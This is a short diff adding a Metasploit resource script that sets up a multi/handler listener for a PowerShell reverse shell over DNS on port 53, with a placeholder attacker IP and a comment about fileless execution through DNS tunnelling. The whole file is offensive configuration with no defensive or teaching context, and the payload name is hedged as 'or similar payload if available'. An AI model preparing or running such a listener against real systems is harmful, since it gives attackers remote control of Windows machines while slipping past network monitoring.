@@ -1,0 +1,10 @@
+# PowerShell Reverse DNS Shell
+use exploit/multi/handler
+set payload windows/powershell_reverse_tcp_dns   # or similar payload if available
+set LHOST YOUR_IP
+set LPORT 53
+set ExitOnSession false
+# run -j
+
+# INSTRUCTIONS:
+# PowerShell-based DNS tunneling for fileless execution
